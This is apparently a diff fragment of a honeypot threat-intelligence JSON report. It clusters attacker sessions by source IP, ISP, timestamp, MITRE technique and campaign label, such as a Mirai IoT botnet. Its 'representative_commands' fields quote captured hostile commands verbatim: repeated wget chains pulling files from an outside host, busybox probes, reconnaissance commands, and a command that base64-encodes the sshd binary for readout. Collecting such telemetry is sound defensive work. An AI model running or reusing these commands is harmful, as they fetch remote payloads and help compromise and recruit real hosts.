-        "wget https://modern-gaming.net/T5cX4I8?Awnlr1FZ=jTxA; sleep 1; wget https://modern-gaming.net/zdMgJDEG4KOiT?6OQ0es=2DZ; sleep 1; wget https://modern-gaming.net/vxoaVrmD5?9JfiP7djU=iBK; sleep 1; wget https://modern-gaming.net/K9s?kKxbYpuy8=7OgVM9; sleep 1; wget https://modern-gaming.net/nwCMq?2bxpjQ=C51; sleep 1; wget https://modern-gaming.net/r3z4FfRhMW?hS1DwNF=8Wp; sleep 1; wget https://modern-gaming.net/qPg7yzG89f?KfrQ63=Vdli; sleep 1; wget https://modern-gaming.net/i3yv1cYgMFtq5b?YDOH0m=mNRL; sleep 1; wg",
-        "wget https://modern-gaming.net/T5cX4I8?Awnlr1FZ=jTxA; sleep 1; wget https://modern-gaming.net/zdMgJDEG4KOiT?6OQ0es=2DZ; sleep 1; wget https://modern-gaming.net/vxoaVrmD5?9JfiP7djU=iBK; sleep 1; wget https://modern-gaming.net/K9s?kKxbYpuy8=7OgVM9; sleep 1; wget https://modern-gaming.net/nwCMq?2bxpjQ=C51; sleep 1; wget https://modern-gaming.net/r3z4FfRhMW?hS1DwNF=8Wp; sleep 1; wget https://modern-gaming.net/qPg7yzG89f?KfrQ63=Vdli; sleep 1; wget https://modern-gaming.net/i3yv1cYgMFtq5b?YDOH0m=mNRL; sleep 1; wg",
-        "wget https://modern-gaming.net/T5cX4I8?Awnlr1FZ=jTxA; sleep 1; wget https://modern-gaming.net/zdMgJDEG4KOiT?6OQ0es=2DZ; sleep 1; wget https://modern-gaming.net/vxoaVrmD5?9JfiP7djU=iBK; sleep 1; wget https://modern-gaming.net/K9s?kKxbYpuy8=7OgVM9; sleep 1; wget https://modern-gaming.net/nwCMq?2bxpjQ=C51; sleep 1; wget https://modern-gaming.net/r3z4FfRhMW?hS1DwNF=8Wp; sleep 1; wget https://modern-gaming.net/qPg7yzG89f?KfrQ63=Vdli; sleep 1; wget https://modern-gaming.net/i3yv1cYgMFtq5b?YDOH0m=mNRL; sleep 1; wg",
-        "wget https://modern-gaming.net/T5cX4I8?Awnlr1FZ=jTxA; sleep 1; wget https://modern-gaming.net/zdMgJDEG4KOiT?6OQ0es=2DZ; sleep 1; wget https://modern-gaming.net/vxoaVrmD5?9JfiP7djU=iBK; sleep 1; wget https://modern-gaming.net/K9s?kKxbYpuy8=7OgVM9; sleep 1; wget https://modern-gaming.net/nwCMq?2bxpjQ=C51; sleep 1; wget https://modern-gaming.net/r3z4FfRhMW?hS1DwNF=8Wp; sleep 1; wget https://modern-gaming.net/qPg7yzG89f?KfrQ63=Vdli; sleep 1; wget https://modern-gaming.net/i3yv1cYgMFtq5b?YDOH0m=mNRL; sleep 1; wg",
-        "wget https://modern-gaming.net/T5cX4I8?Awnlr1FZ=jTxA; sleep 1; wget https://modern-gaming.net/zdMgJDEG4KOiT?6OQ0es=2DZ; sleep 1; wget https://modern-gaming.net/vxoaVrmD5?9JfiP7djU=iBK; sleep 1; wget https://modern-gaming.net/K9s?kKxbYpuy8=7OgVM9; sleep 1; wget https://modern-gaming.net/nwCMq?2bxpjQ=C51; sleep 1; wget https://modern-gaming.net/r3z4FfRhMW?hS1DwNF=8Wp; sleep 1; wget https://modern-gaming.net/qPg7yzG89f?KfrQ63=Vdli; sleep 1; wget https://modern-gaming.net/i3yv1cYgMFtq5b?YDOH0m=mNRL; sleep 1; wg",
-        "wget https://modern-gaming.net/T5cX4I8?Awnlr1FZ=jTxA; sleep 1; wget https://modern-gaming.net/zdMgJDEG4KOiT?6OQ0es=2DZ; sleep 1; wget https://modern-gaming.net/vxoaVrmD5?9JfiP7djU=iBK; sleep 1; wget https://modern-gaming.net/K9s?kKxbYpuy8=7OgVM9; sleep 1; wget https://modern-gaming.net/nwCMq?2bxpjQ=C51; sleep 1; wget https://modern-gaming.net/r3z4FfRhMW?hS1DwNF=8Wp; sleep 1; wget https://modern-gaming.net/qPg7yzG89f?KfrQ63=Vdli; sleep 1; wget https://modern-gaming.net/i3yv1cYgMFtq5b?YDOH0m=mNRL; sleep 1; wg",
-        "wget https://modern-gaming.net/T5cX4I8?Awnlr1FZ=jTxA; sleep 1; wget https://modern-gaming.net/zdMgJDEG4KOiT?6OQ0es=2DZ; sleep 1; wget https://modern-gaming.net/vxoaVrmD5?9JfiP7djU=iBK; sleep 1; wget https://modern-gaming.net/K9s?kKxbYpuy8=7OgVM9; sleep 1; wget https://modern-gaming.net/nwCMq?2bxpjQ=C51; sleep 1; wget https://modern-gaming.net/r3z4FfRhMW?hS1DwNF=8Wp; sleep 1; wget https://modern-gaming.net/qPg7yzG89f?KfrQ63=Vdli; sleep 1; wget https://modern-gaming.net/i3yv1cYgMFtq5b?YDOH0m=mNRL; sleep 1; wg",
-        "wget https://modern-gaming.net/T5cX4I8?Awnlr1FZ=jTxA; sleep 1; wget https://modern-gaming.net/zdMgJDEG4KOiT?6OQ0es=2DZ; sleep 1; wget https://modern-gaming.net/vxoaVrmD5?9JfiP7djU=iBK; sleep 1; wget https://modern-gaming.net/K9s?kKxbYpuy8=7OgVM9; sleep 1; wget https://modern-gaming.net/nwCMq?2bxpjQ=C51; sleep 1; wget https://modern-gaming.net/r3z4FfRhMW?hS1DwNF=8Wp; sleep 1; wget https://modern-gaming.net/qPg7yzG89f?KfrQ63=Vdli; sleep 1; wget https://modern-gaming.net/i3yv1cYgMFtq5b?YDOH0m=mNRL; sleep 1; wg",
-        "wget https://modern-gaming.net/T5cX4I8?Awnlr1FZ=jTxA; sleep 1; wget https://modern-gaming.net/zdMgJDEG4KOiT?6OQ0es=2DZ; sleep 1; wget https://modern-gaming.net/vxoaVrmD5?9JfiP7djU=iBK; sleep 1; wget https://modern-gaming.net/K9s?kKxbYpuy8=7OgVM9; sleep 1; wget https://modern-gaming.net/nwCMq?2bxpjQ=C51; sleep 1; wget https://modern-gaming.net/r3z4FfRhMW?hS1DwNF=8Wp; sleep 1; wget https://modern-gaming.net/qPg7yzG89f?KfrQ63=Vdli; sleep 1; wget https://modern-gaming.net/i3yv1cYgMFtq5b?YDOH0m=mNRL; sleep 1; wg",
-        "wget https://modern-gaming.net/T5cX4I8?Awnlr1FZ=jTxA; sleep 1; wget https://modern-gaming.net/zdMgJDEG4KOiT?6OQ0es=2DZ; sleep 1; wget https://modern-gaming.net/vxoaVrmD5?9JfiP7djU=iBK; sleep 1; wget https://modern-gaming.net/K9s?kKxbYpuy8=7OgVM9; sleep 1; wget https://modern-gaming.net/nwCMq?2bxpjQ=C51; sleep 1; wget https://modern-gaming.net/r3z4FfRhMW?hS1DwNF=8Wp; sleep 1; wget https://modern-gaming.net/qPg7yzG89f?KfrQ63=Vdli; sleep 1; wget https://modern-gaming.net/i3yv1cYgMFtq5b?YDOH0m=mNRL; sleep 1; wg"
+        "ps -ef;sudo netstat -anltp;"
       ],
       "members": [
         {
-          "session_id": "IR-76eeeafe906b",
-          "src_ip": "123.0.24.149",
-          "country": "BD",
-          "isp": "Icon Infotech Limited",
-          "command_count": 15,
-          "timestamp": "2026-12-29T17:51:22.101396Z"
+          "session_id": "IR-81b7aa2d1cf2",
+          "src_ip": "102.220.88.35",
+          "country": "HK",
+          "isp": "Telkom SA Ltd.",
+          "command_count": 1,
+          "timestamp": "2026-12-30T01:51:23.980647Z"
+        },
+        {
+          "session_id": "IR-1dd159f941cb",
+          "src_ip": "102.220.88.35",
+          "country": "HK",
+          "isp": "Telkom SA Ltd.",
+          "command_count": 1,
+          "timestamp": "2026-12-30T02:37:40.746274Z"
         }
       ]
     },
@@ -295,827 +198,22 @@
       "matched_campaigns": [],
       "session_count": 1,
       "unique_ips": [
-        "136.176.239.96"
+        "197.26.67.159"
       ],
       "unique_ip_count": 1,
-      "sequence_hash": "1142fe04128d8159",
-      "ttps": [
-        {
-          "id": "T1105",
-          "name": "Ingress Tool Transfer"
-        }
-      ],
-      "representative_commands": [
-        "wget https://modern-gaming.net/abPCwem4S?ueXAMqj=EMuNaG; sleep 1; wget https://modern-gaming.net/RUgcJ?647KOcyDk=AvkN6; sleep 1; wget https://modern-gaming.net/jf8nZLQ1hbEWkz?CcHNYd=KbteYA; sleep 1; wget https://modern-gaming.net/dtMV47p?g8rsC2N=u24E; sleep 1; wget https://modern-gaming.net/raMR?1ohKw7=8e; sleep 1; wget https://modern-gaming.net/buR?M5jxCuc=c; sleep 1; wget https://modern-gaming.net/086TuLlhIpqfGc9?FT0YDv=n9yjO; sleep 1; wget https://modern-gaming.net/9QndeN7vjJuVZ?tCOwEcxd=fFS97; sleep 1;",
-        "wget https://modern-gaming.net/abPCwem4S?ueXAMqj=EMuNaG; sleep 1; wget https://modern-gaming.net/RUgcJ?647KOcyDk=AvkN6; sleep 1; wget https://modern-gaming.net/jf8nZLQ1hbEWkz?CcHNYd=KbteYA; sleep 1; wget https://modern-gaming.net/dtMV47p?g8rsC2N=u24E; sleep 1; wget https://modern-gaming.net/raMR?1ohKw7=8e; sleep 1; wget https://modern-gaming.net/buR?M5jxCuc=c; sleep 1; wget https://modern-gaming.net/086TuLlhIpqfGc9?FT0YDv=n9yjO; sleep 1; wget https://modern-gaming.net/9QndeN7vjJuVZ?tCOwEcxd=fFS97; sleep 1;",
-        "wget https://modern-gaming.net/abPCwem4S?ueXAMqj=EMuNaG; sleep 1; wget https://modern-gaming.net/RUgcJ?647KOcyDk=AvkN6; sleep 1; wget https://modern-gaming.net/jf8nZLQ1hbEWkz?CcHNYd=KbteYA; sleep 1; wget https://modern-gaming.net/dtMV47p?g8rsC2N=u24E; sleep 1; wget https://modern-gaming.net/raMR?1ohKw7=8e; sleep 1; wget https://modern-gaming.net/buR?M5jxCuc=c; sleep 1; wget https://modern-gaming.net/086TuLlhIpqfGc9?FT0YDv=n9yjO; sleep 1; wget https://modern-gaming.net/9QndeN7vjJuVZ?tCOwEcxd=fFS97; sleep 1;",
-        "wget https://modern-gaming.net/abPCwem4S?ueXAMqj=EMuNaG; sleep 1; wget https://modern-gaming.net/RUgcJ?647KOcyDk=AvkN6; sleep 1; wget https://modern-gaming.net/jf8nZLQ1hbEWkz?CcHNYd=KbteYA; sleep 1; wget https://modern-gaming.net/dtMV47p?g8rsC2N=u24E; sleep 1; wget https://modern-gaming.net/raMR?1ohKw7=8e; sleep 1; wget https://modern-gaming.net/buR?M5jxCuc=c; sleep 1; wget https://modern-gaming.net/086TuLlhIpqfGc9?FT0YDv=n9yjO; sleep 1; wget https://modern-gaming.net/9QndeN7vjJuVZ?tCOwEcxd=fFS97; sleep 1;",
-        "wget https://modern-gaming.net/abPCwem4S?ueXAMqj=EMuNaG; sleep 1; wget https://modern-gaming.net/RUgcJ?647KOcyDk=AvkN6; sleep 1; wget https://modern-gaming.net/jf8nZLQ1hbEWkz?CcHNYd=KbteYA; sleep 1; wget https://modern-gaming.net/dtMV47p?g8rsC2N=u24E; sleep 1; wget https://modern-gaming.net/raMR?1ohKw7=8e; sleep 1; wget https://modern-gaming.net/buR?M5jxCuc=c; sleep 1; wget https://modern-gaming.net/086TuLlhIpqfGc9?FT0YDv=n9yjO; sleep 1; wget https://modern-gaming.net/9QndeN7vjJuVZ?tCOwEcxd=fFS97; sleep 1;",
-        "wget https://modern-gaming.net/abPCwem4S?ueXAMqj=EMuNaG; sleep 1; wget https://modern-gaming.net/RUgcJ?647KOcyDk=AvkN6; sleep 1; wget https://modern-gaming.net/jf8nZLQ1hbEWkz?CcHNYd=KbteYA; sleep 1; wget https://modern-gaming.net/dtMV47p?g8rsC2N=u24E; sleep 1; wget https://modern-gaming.net/raMR?1ohKw7=8e; sleep 1; wget https://modern-gaming.net/buR?M5jxCuc=c; sleep 1; wget https://modern-gaming.net/086TuLlhIpqfGc9?FT0YDv=n9yjO; sleep 1; wget https://modern-gaming.net/9QndeN7vjJuVZ?tCOwEcxd=fFS97; sleep 1;",
-        "wget https://modern-gaming.net/abPCwem4S?ueXAMqj=EMuNaG; sleep 1; wget https://modern-gaming.net/RUgcJ?647KOcyDk=AvkN6; sleep 1; wget https://modern-gaming.net/jf8nZLQ1hbEWkz?CcHNYd=KbteYA; sleep 1; wget https://modern-gaming.net/dtMV47p?g8rsC2N=u24E; sleep 1; wget https://modern-gaming.net/raMR?1ohKw7=8e; sleep 1; wget https://modern-gaming.net/buR?M5jxCuc=c; sleep 1; wget https://modern-gaming.net/086TuLlhIpqfGc9?FT0YDv=n9yjO; sleep 1; wget https://modern-gaming.net/9QndeN7vjJuVZ?tCOwEcxd=fFS97; sleep 1;",
-        "wget https://modern-gaming.net/abPCwem4S?ueXAMqj=EMuNaG; sleep 1; wget https://modern-gaming.net/RUgcJ?647KOcyDk=AvkN6; sleep 1; wget https://modern-gaming.net/jf8nZLQ1hbEWkz?CcHNYd=KbteYA; sleep 1; wget https://modern-gaming.net/dtMV47p?g8rsC2N=u24E; sleep 1; wget https://modern-gaming.net/raMR?1ohKw7=8e; sleep 1; wget https://modern-gaming.net/buR?M5jxCuc=c; sleep 1; wget https://modern-gaming.net/086TuLlhIpqfGc9?FT0YDv=n9yjO; sleep 1; wget https://modern-gaming.net/9QndeN7vjJuVZ?tCOwEcxd=fFS97; sleep 1;",
-        "wget https://modern-gaming.net/abPCwem4S?ueXAMqj=EMuNaG; sleep 1; wget https://modern-gaming.net/RUgcJ?647KOcyDk=AvkN6; sleep 1; wget https://modern-gaming.net/jf8nZLQ1hbEWkz?CcHNYd=KbteYA; sleep 1; wget https://modern-gaming.net/dtMV47p?g8rsC2N=u24E; sleep 1; wget https://modern-gaming.net/raMR?1ohKw7=8e; sleep 1; wget https://modern-gaming.net/buR?M5jxCuc=c; sleep 1; wget https://modern-gaming.net/086TuLlhIpqfGc9?FT0YDv=n9yjO; sleep 1; wget https://modern-gaming.net/9QndeN7vjJuVZ?tCOwEcxd=fFS97; sleep 1;",
-        "wget https://modern-gaming.net/abPCwem4S?ueXAMqj=EMuNaG; sleep 1; wget https://modern-gaming.net/RUgcJ?647KOcyDk=AvkN6; sleep 1; wget https://modern-gaming.net/jf8nZLQ1hbEWkz?CcHNYd=KbteYA; sleep 1; wget https://modern-gaming.net/dtMV47p?g8rsC2N=u24E; sleep 1; wget https://modern-gaming.net/raMR?1ohKw7=8e; sleep 1; wget https://modern-gaming.net/buR?M5jxCuc=c; sleep 1; wget https://modern-gaming.net/086TuLlhIpqfGc9?FT0YDv=n9yjO; sleep 1; wget https://modern-gaming.net/9QndeN7vjJuVZ?tCOwEcxd=fFS97; sleep 1;"
-      ],
-      "members": [
-        {
-          "session_id": "IR-c89baf6a56b5",
-          "src_ip": "136.176.239.96",
-          "country": "NL",
-          "isp": "Mullvad VPN AB",
-          "command_count": 15,
-          "timestamp": "2026-12-29T17:51:22.569821Z"
-        }
-      ]
-    },
-    {
-      "cluster_id": "CLU-007",
-      "is_campaign": false,
-      "campaign_name": null,
-      "campaign_severity": null,
-      "campaign_description": null,
-      "matched_campaigns": [],
-      "session_count": 1,
-      "unique_ips": [
-        "130.93.44.160"
-      ],
-      "unique_ip_count": 1,
-      "sequence_hash": "e9dd3d4b4c5132e2",
-      "ttps": [
-        {
-          "id": "T1105",
-          "name": "Ingress Tool Transfer"
-        }
-      ],
-      "representative_commands": [
-        "wget https://modern-gaming.net/AwfElV4eJXn?dCxHujKr6=N; sleep 1; wget https://modern-gaming.net/6MBJuWQPXg?nsduzD1=UbuH; sleep 1; wget https://modern-gaming.net/yXrp?QZxPJ5=0kl; sleep 1; wget https://modern-gaming.net/KsyJY?QBfZgDw=IBPEZW; sleep 1; wget https://modern-gaming.net/4x1ZTmEw3l?PqJBbG9Z=dOVwb; sleep 1; wget https://modern-gaming.net/3hW5OHnBQ?6rQdhogJ=wOqIH; sleep 1; wget https://modern-gaming.net/WZuH?Q4UpRF9rd=AOp2dh; sleep 1; wget https://modern-gaming.net/rS259i?AoNSHYslC=VLMv; sleep 1; wget",
-        "wget https://modern-gaming.net/AwfElV4eJXn?dCxHujKr6=N; sleep 1; wget https://modern-gaming.net/6MBJuWQPXg?nsduzD1=UbuH; sleep 1; wget https://modern-gaming.net/yXrp?QZxPJ5=0kl; sleep 1; wget https://modern-gaming.net/KsyJY?QBfZgDw=IBPEZW; sleep 1; wget https://modern-gaming.net/4x1ZTmEw3l?PqJBbG9Z=dOVwb; sleep 1; wget https://modern-gaming.net/3hW5OHnBQ?6rQdhogJ=wOqIH; sleep 1; wget https://modern-gaming.net/WZuH?Q4UpRF9rd=AOp2dh; sleep 1; wget https://modern-gaming.net/rS259i?AoNSHYslC=VLMv; sleep 1; wget",
-        "wget https://modern-gaming.net/AwfElV4eJXn?dCxHujKr6=N; sleep 1; wget https://modern-gaming.net/6MBJuWQPXg?nsduzD1=UbuH; sleep 1; wget https://modern-gaming.net/yXrp?QZxPJ5=0kl; sleep 1; wget https://modern-gaming.net/KsyJY?QBfZgDw=IBPEZW; sleep 1; wget https://modern-gaming.net/4x1ZTmEw3l?PqJBbG9Z=dOVwb; sleep 1; wget https://modern-gaming.net/3hW5OHnBQ?6rQdhogJ=wOqIH; sleep 1; wget https://modern-gaming.net/WZuH?Q4UpRF9rd=AOp2dh; sleep 1; wget https://modern-gaming.net/rS259i?AoNSHYslC=VLMv; sleep 1; wget",
-        "wget https://modern-gaming.net/AwfElV4eJXn?dCxHujKr6=N; sleep 1; wget https://modern-gaming.net/6MBJuWQPXg?nsduzD1=UbuH; sleep 1; wget https://modern-gaming.net/yXrp?QZxPJ5=0kl; sleep 1; wget https://modern-gaming.net/KsyJY?QBfZgDw=IBPEZW; sleep 1; wget https://modern-gaming.net/4x1ZTmEw3l?PqJBbG9Z=dOVwb; sleep 1; wget https://modern-gaming.net/3hW5OHnBQ?6rQdhogJ=wOqIH; sleep 1; wget https://modern-gaming.net/WZuH?Q4UpRF9rd=AOp2dh; sleep 1; wget https://modern-gaming.net/rS259i?AoNSHYslC=VLMv; sleep 1; wget",
-        "wget https://modern-gaming.net/AwfElV4eJXn?dCxHujKr6=N; sleep 1; wget https://modern-gaming.net/6MBJuWQPXg?nsduzD1=UbuH; sleep 1; wget https://modern-gaming.net/yXrp?QZxPJ5=0kl; sleep 1; wget https://modern-gaming.net/KsyJY?QBfZgDw=IBPEZW; sleep 1; wget https://modern-gaming.net/4x1ZTmEw3l?PqJBbG9Z=dOVwb; sleep 1; wget https://modern-gaming.net/3hW5OHnBQ?6rQdhogJ=wOqIH; sleep 1; wget https://modern-gaming.net/WZuH?Q4UpRF9rd=AOp2dh; sleep 1; wget https://modern-gaming.net/rS259i?AoNSHYslC=VLMv; sleep 1; wget",
-        "wget https://modern-gaming.net/AwfElV4eJXn?dCxHujKr6=N; sleep 1; wget https://modern-gaming.net/6MBJuWQPXg?nsduzD1=UbuH; sleep 1; wget https://modern-gaming.net/yXrp?QZxPJ5=0kl; sleep 1; wget https://modern-gaming.net/KsyJY?QBfZgDw=IBPEZW; sleep 1; wget https://modern-gaming.net/4x1ZTmEw3l?PqJBbG9Z=dOVwb; sleep 1; wget https://modern-gaming.net/3hW5OHnBQ?6rQdhogJ=wOqIH; sleep 1; wget https://modern-gaming.net/WZuH?Q4UpRF9rd=AOp2dh; sleep 1; wget https://modern-gaming.net/rS259i?AoNSHYslC=VLMv; sleep 1; wget",
-        "wget https://modern-gaming.net/AwfElV4eJXn?dCxHujKr6=N; sleep 1; wget https://modern-gaming.net/6MBJuWQPXg?nsduzD1=UbuH; sleep 1; wget https://modern-gaming.net/yXrp?QZxPJ5=0kl; sleep 1; wget https://modern-gaming.net/KsyJY?QBfZgDw=IBPEZW; sleep 1; wget https://modern-gaming.net/4x1ZTmEw3l?PqJBbG9Z=dOVwb; sleep 1; wget https://modern-gaming.net/3hW5OHnBQ?6rQdhogJ=wOqIH; sleep 1; wget https://modern-gaming.net/WZuH?Q4UpRF9rd=AOp2dh; sleep 1; wget https://modern-gaming.net/rS259i?AoNSHYslC=VLMv; sleep 1; wget",
-        "wget https://modern-gaming.net/AwfElV4eJXn?dCxHujKr6=N; sleep 1; wget https://modern-gaming.net/6MBJuWQPXg?nsduzD1=UbuH; sleep 1; wget https://modern-gaming.net/yXrp?QZxPJ5=0kl; sleep 1; wget https://modern-gaming.net/KsyJY?QBfZgDw=IBPEZW; sleep 1; wget https://modern-gaming.net/4x1ZTmEw3l?PqJBbG9Z=dOVwb; sleep 1; wget https://modern-gaming.net/3hW5OHnBQ?6rQdhogJ=wOqIH; sleep 1; wget https://modern-gaming.net/WZuH?Q4UpRF9rd=AOp2dh; sleep 1; wget https://modern-gaming.net/rS259i?AoNSHYslC=VLMv; sleep 1; wget",
-        "wget https://modern-gaming.net/AwfElV4eJXn?dCxHujKr6=N; sleep 1; wget https://modern-gaming.net/6MBJuWQPXg?nsduzD1=UbuH; sleep 1; wget https://modern-gaming.net/yXrp?QZxPJ5=0kl; sleep 1; wget https://modern-gaming.net/KsyJY?QBfZgDw=IBPEZW; sleep 1; wget https://modern-gaming.net/4x1ZTmEw3l?PqJBbG9Z=dOVwb; sleep 1; wget https://modern-gaming.net/3hW5OHnBQ?6rQdhogJ=wOqIH; sleep 1; wget https://modern-gaming.net/WZuH?Q4UpRF9rd=AOp2dh; sleep 1; wget https://modern-gaming.net/rS259i?AoNSHYslC=VLMv; sleep 1; wget",
-        "wget https://modern-gaming.net/AwfElV4eJXn?dCxHujKr6=N; sleep 1; wget https://modern-gaming.net/6MBJuWQPXg?nsduzD1=UbuH; sleep 1; wget https://modern-gaming.net/yXrp?QZxPJ5=0kl; sleep 1; wget https://modern-gaming.net/KsyJY?QBfZgDw=IBPEZW; sleep 1; wget https://modern-gaming.net/4x1ZTmEw3l?PqJBbG9Z=dOVwb; sleep 1; wget https://modern-gaming.net/3hW5OHnBQ?6rQdhogJ=wOqIH; sleep 1; wget https://modern-gaming.net/WZuH?Q4UpRF9rd=AOp2dh; sleep 1; wget https://modern-gaming.net/rS259i?AoNSHYslC=VLMv; sleep 1; wget"
-      ],
-      "members": [
-        {
-          "session_id": "IR-aa779d334bbc",
-          "src_ip": "130.93.44.160",
-          "country": "FR",
-          "isp": "INIT SYS SAS",
-          "command_count": 15,
-          "timestamp": "2026-12-29T17:51:39.584606Z"
-        }
-      ]
-    },
-    {
-      "cluster_id": "CLU-008",
-      "is_campaign": false,
-      "campaign_name": null,
-      "campaign_severity": null,
-      "campaign_description": null,
-      "matched_campaigns": [],
-      "session_count": 1,
-      "unique_ips": [
-        "35.206.190.200"
-      ],
-      "unique_ip_count": 1,
-      "sequence_hash": "854a6565ca07c77a",
+      "sequence_hash": "e97166b54500da3a",
       "ttps": [],
       "representative_commands": [
-        "User-Agent: nerva/1.0",
-        "Content-Length: 399",
-        "Content-Type: text/xml; charset=utf-8",
-        "Soapaction:",
-        "Accept-Encoding: gzip",
-        "<?xml version=\"1.0\" encoding=\"UTF-8\"?>",
-        "<SOAP-ENV:Envelope xmlns:SOAP-ENV=\"http://schemas.xmlsoap.org/soap/envelope/\"",
-        "xmlns:xsd=\"http://www.w3.org/2001/XMLSchema\"",
-        "xmlns:xsi=\"http://www.w3.org/2001/XMLSchema-instance\"",
-        "xmlns:vbox=\"http://www.virtualbox.org/\">"
+        "enable"
       ],
       "members": [
         {
-          "session_id": "IR-572495d7ee42",
-          "src_ip": "35.206.190.200",
-          "country": "BE",
-          "isp": "Google LLC",
-          "command_count": 13,
-          "timestamp": "2026-12-29T08:33:56.746829Z"
-        }
-      ]
-    },
-    {
-      "cluster_id": "CLU-009",
-      "is_campaign": true,
-      "campaign_name": "Mirai/IoT Botnet",
-      "campaign_severity": "HIGH",
-      "campaign_description": "Mirai-family IoT botnet. Executes busybox payloads for DDoS bot recruitment.",
-      "matched_campaigns": [
-        {
-          "name": "Mirai/IoT Botnet",
-          "ttps": [
-            "T1105",
-            "T1059.004"
-          ],
-          "severity": "HIGH",
-          "description": "Mirai-family IoT botnet. Executes busybox payloads for DDoS bot recruitment.",
-          "pattern_hits": 2,
-          "pattern_total": 3
-        }
-      ],
-      "session_count": 1,
-      "unique_ips": [
-        "91.106.54.163"
-      ],
-      "unique_ip_count": 1,
-      "sequence_hash": "a714c0563200793d",
-      "ttps": [
-        {
-          "id": "T1082",
-          "name": "System Information Discovery"
-        },
-        {
-          "id": "T1592",
-          "name": "Gather Victim Host Info"
-        },
-        {
-          "id": "T1105",
-          "name": "T1105"
-        },
-        {
-          "id": "T1059.004",
-          "name": "T1059.004"
-        }
-      ],
-      "representative_commands": [
-        "enable",
-        "system",
-        "shell",
-        "sh",
-        "cat /proc/mounts; /bin/busybox FIKXE"
-      ],
-      "members": [
-        {
-          "session_id": "IR-5a434d8e879d",
-          "src_ip": "91.106.54.163",
-          "country": "IQ",
-          "isp": "Halasat LTD",
-          "command_count": 5,
-          "timestamp": "2026-12-29T06:43:19.150188Z"
-        }
-      ]
-    },
-    {
-      "cluster_id": "CLU-010",
-      "is_campaign": false,
-      "campaign_name": null,
-      "campaign_severity": null,
-      "campaign_description": null,
-      "matched_campaigns": [],
-      "session_count": 1,
-      "unique_ips": [
-        "47.84.239.144"
-      ],
-      "unique_ip_count": 1,
-      "sequence_hash": "d391e788f7f56d56",
-      "ttps": [],
-      "representative_commands": [
-        "USER test",
-        "USER test",
-        "USER test",
-        "USER test"
-      ],
-      "members": [
-        {
-          "session_id": "IR-f04db3b141fa",
-          "src_ip": "47.84.239.144",
-          "country": "SG",
-          "isp": "Alibaba Cloud LLC",
-          "command_count": 4,
-          "timestamp": "2026-12-29T08:59:00.519946Z"
-        }
-      ]
-    },
-    {
-      "cluster_id": "CLU-011",
-      "is_campaign": false,
-      "campaign_name": null,
-      "campaign_severity": null,
-      "campaign_description": null,
-      "matched_campaigns": [],
-      "session_count": 3,
-      "unique_ips": [
-        "35.237.89.18"
-      ],
-      "unique_ip_count": 1,
-      "sequence_hash": "2e3aebb7b939fa1c",
-      "ttps": [],
-      "representative_commands": [
-        "User-Agent: python-requests/2.32.3",
-        "Accept-Encoding: gzip, deflate",
-        "Accept: */*",
-        "Connection: keep-alive"
-      ],
-      "members": [
-        {
-          "session_id": "IR-4248aa0c2509",
-          "src_ip": "35.237.89.18",
-          "country": "US",
-          "isp": "Google LLC",
-          "command_count": 4,
-          "timestamp": "2026-12-29T11:58:57.304360Z"
-        }
-      ]
-    },
-    {
-      "cluster_id": "CLU-012",
-      "is_campaign": true,
-      "campaign_name": "Mirai/IoT Botnet",
-      "campaign_severity": "HIGH",
-      "campaign_description": "Mirai-family IoT botnet. Executes busybox payloads for DDoS bot recruitment.",
-      "matched_campaigns": [
-        {
-          "name": "Mirai/IoT Botnet",
-          "ttps": [
-            "T1105",
-            "T1059.004"
-          ],
-          "severity": "HIGH",
-          "description": "Mirai-family IoT botnet. Executes busybox payloads for DDoS bot recruitment.",
-          "pattern_hits": 2,
-          "pattern_total": 3
-        }
-      ],
-      "session_count": 3,
-      "unique_ips": [
-        "92.118.39.14",
-        "80.94.92.69"
-      ],
-      "unique_ip_count": 2,
-      "sequence_hash": "247e5eacc7fee14d",
-      "ttps": [
-        {
-          "id": "T1082",
-          "name": "System Information Discovery"
-        },
-        {
-          "id": "T1105",
-          "name": "T1105"
-        },
-        {
-          "id": "T1059.004",
-          "name": "T1059.004"
-        }
-      ],
-      "representative_commands": [
-        "echo SHELL_TEST",
-        "/bin/busybox TEST",
-        "cat /proc",
-        "./"
-      ],
-      "members": [
-        {
-          "session_id": "IR-fa22400e3223",
-          "src_ip": "80.94.92.69",
-          "country": "RO",
-          "isp": "TECHOFF SRV LIMITED",
-          "command_count": 4,
-          "timestamp": "2026-12-29T12:34:44.391792Z"
-        },
-        {
-          "session_id": "IR-c16b38f0dc6a",
-          "src_ip": "92.118.39.14",
-          "country": "RO",
-          "isp": "DMZHOST",
-          "command_count": 4,
-          "timestamp": "2026-12-29T16:20:45.011862Z"
-        },
-        {
-          "session_id": "IR-c1376bd93a86",
-          "src_ip": "80.94.92.69",
-          "country": "RO",
-          "isp": "TECHOFF SRV LIMITED",
-          "command_count": 4,
-          "timestamp": "2026-12-29T18:35:23.409184Z"
-        }
-      ]
-    },
-    {
-      "cluster_id": "CLU-013",
-      "is_campaign": false,
-      "campaign_name": null,
-      "campaign_severity": null,
-      "campaign_description": null,
-      "matched_campaigns": [],
-      "session_count": 1,
-      "unique_ips": [
-        "121.157.205.78"
-      ],
-      "unique_ip_count": 1,
-      "sequence_hash": "0cc1e0209dc84005",
-      "ttps": [
-        {
-          "id": "T1140",
-          "name": "Deobfuscate/Decode Files"
-        }
-      ],
-      "representative_commands": [
-        "BIN=$(command -v sshd 2>/dev/null || true); [ -z \"$BIN\" ] && [ -f /usr/sbin/sshd ] && BIN=/usr/sbin/sshd; [ -z \"$BIN\" ] && [ -f /sbin/sshd ] && BIN=/sbin/sshd; [ -n \"$BIN\" ] && base64 -w0 \"$BIN\"",
-        "command -v sshd 2 > /dev/null",
-        "true"
-      ],
-      "members": [
-        {
-          "session_id": "IR-f5a3015f1c89",
-          "src_ip": "121.157.205.78",
-          "country": "KR",
-          "isp": "Korea Telecom",
-          "command_count": 3,
-          "timestamp": "2026-12-29T07:41:40.150918Z"
-        }
-      ]
-    },
-    {
-      "cluster_id": "CLU-014",
-      "is_campaign": true,
-      "campaign_name": "Mirai/IoT Botnet",
-      "campaign_severity": "HIGH",
-      "campaign_description": "Mirai-family IoT botnet. Executes busybox payloads for DDoS bot recruitment.",
-      "matched_campaigns": [
-        {
-          "name": "Mirai/IoT Botnet",
-          "ttps": [
-            "T1105",
-            "T1059.004"
-          ],
-          "severity": "HIGH",
-          "description": "Mirai-family IoT botnet. Executes busybox payloads for DDoS bot recruitment.",
-          "pattern_hits": 2,
-          "pattern_total": 3
-        }
-      ],
-      "session_count": 1,
-      "unique_ips": [
-        "79.124.40.86"
-      ],
-      "unique_ip_count": 1,
